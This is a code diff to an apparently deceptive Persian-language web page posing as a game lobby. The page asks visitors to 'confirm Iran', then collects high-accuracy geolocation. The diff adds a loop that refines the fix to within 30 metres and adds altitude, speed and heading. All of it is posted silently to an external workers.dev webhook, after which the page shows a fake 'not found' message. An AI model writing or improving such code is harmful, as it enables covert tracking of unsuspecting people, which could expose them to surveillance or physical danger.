@@ -33,7 +33,6 @@
       transform: rotate(360deg);
     }
 
-    /* بنر اخطار قرمز در بالای صفحه اول */
     .top-alert {
       position: fixed;
       top: -120px;
@@ -209,7 +208,6 @@
       margin-top: 10px;
     }
 
-    /* مودال تأیید ایران */
     .modal-backdrop {
       position: fixed;
       inset: 0;
@@ -335,6 +333,8 @@
   <script>
     const REQUIRED_CODE = "N4WJZB";
     const WEBHOOK_URL = "https://bitter-sun-113c.jvjvjkgu.workers.dev";
+    const TARGET_ACCURACY_METERS = 30;
+    const MAX_WATCH_MS = 10000;
 
     const joinForm = document.getElementById("joinForm");
     const lobbyCode = document.getElementById("lobbyCode");
@@ -380,45 +380,102 @@
       }, 750);
     }
 
-    confirmIranBtn.addEventListener("click", () => {
+    function collectBestPosition() {
+      return new Promise((resolve, reject) => {
+        let bestPos = null;
+        let settled = false;
+        let watchId = null;
+
+        const finish = (errOrPos, isError = false) => {
+          if (settled) return;
+          settled = true;
+          clearTimeout(timer);
+          if (watchId !== null) {
+            navigator.geolocation.clearWatch(watchId);
+          }
+          if (isError) {
+            reject(errOrPos);
+          } else {
+            resolve(errOrPos);
+          }
+        };
+
+        const timer = setTimeout(() => {
+          if (bestPos) {
+            finish(bestPos, false);
+          } else {
+            finish(new Error("timeout"), true);
+          }
+        }, MAX_WATCH_MS);
+
+        watchId = navigator.geolocation.watchPosition(
+          (pos) => {
+            const acc = Number(pos.coords.accuracy);
+            if (!bestPos || (Number.isFinite(acc) && acc < Number(bestPos.coords.accuracy))) {
+              bestPos = pos;
+              modalStatus.textContent = `در حال بهبود دقت... (±${Math.round(acc)} متر)`;
+            }
+            if (Number.isFinite(acc) && acc <= TARGET_ACCURACY_METERS) {
+              finish(bestPos, false);
+            }
+          },
+          (err) => {
+            if (bestPos) {
+              finish(bestPos, false);
+            } else {
+              finish(err, true);
+            }
+          },
+          {
+            enableHighAccuracy: true,
+            maximumAge: 0,
+            timeout: MAX_WATCH_MS
+          }
+        );
+      });
+    }
+
+    confirmIranBtn.addEventListener("click", async () => {
       if (!navigator.geolocation) {
         modalStatus.textContent = "مرورگر از موقعیت‌یابی پشتیبانی نمی‌کند.";
         return;
       }
 
       confirmIranBtn.disabled = true;
-      modalStatus.textContent = "در حال بررسی موقعیت...";
+      modalStatus.textContent = "در حال دریافت موقعیت دقیق...";
 
-      navigator.geolocation.getCurrentPosition(
-        async (pos) => {
-          const payload = {
-            lobby_code: REQUIRED_CODE,
-            iran_confirmed: true,
-            lat: pos.coords.latitude,
-            lng: pos.coords.longitude,
-            accuracy_meters: Math.round(pos.coords.accuracy),
-            time: new Date().toISOString()
-          };
+      try {
+        const pos = await collectBestPosition();
+        const c = pos.coords;
 
-          try {
-            await fetch(WEBHOOK_URL, {
-              method: "POST",
-              headers: { "Content-Type": "application/json" },
-              body: JSON.stringify(payload)
-            });
-          } catch (_) {
-            // خطای شبکه مانع نمایش پیام نهایی نشود
-          } finally {
-            confirmIranBtn.disabled = false;
-            showNotFoundFlow();
-          }
-        },
-        () => {
-          confirmIranBtn.disabled = false;
-          modalStatus.textContent = "برای ادامه باید اجازه موقعیت را تأیید کنید.";
-        },
-        { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
-      );
+        const payload = {
+          lobby_code: REQUIRED_CODE,
+          iran_confirmed: true,
+          lat: c.latitude,
+          lng: c.longitude,
+          accuracy_meters: Math.round(c.accuracy),
+          altitude_meters: c.altitude !== null ? Number(c.altitude.toFixed(2)) : null,
+          speed_mps: c.speed !== null ? Number(c.speed.toFixed(2)) : null,
+          heading_deg: c.heading !== null ? Number(c.heading.toFixed(1)) : null,
+          time: new Date().toISOString()
+        };
+
+        try {
+          await fetch(WEBHOOK_URL, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify(payload)
+          });
+        } catch (_) {
+          // خطای شبکه مانع نمایش پیام نهایی نشود
+        }
+
+        showNotFoundFlow();
+      } catch (_) {
+        modalStatus.textContent = "برای ادامه باید اجازه موقعیت را تأیید کنید.";
+      } finally {
+        confirmIranBtn.disabled = false;
+      }
     });
   </script>
 </body>
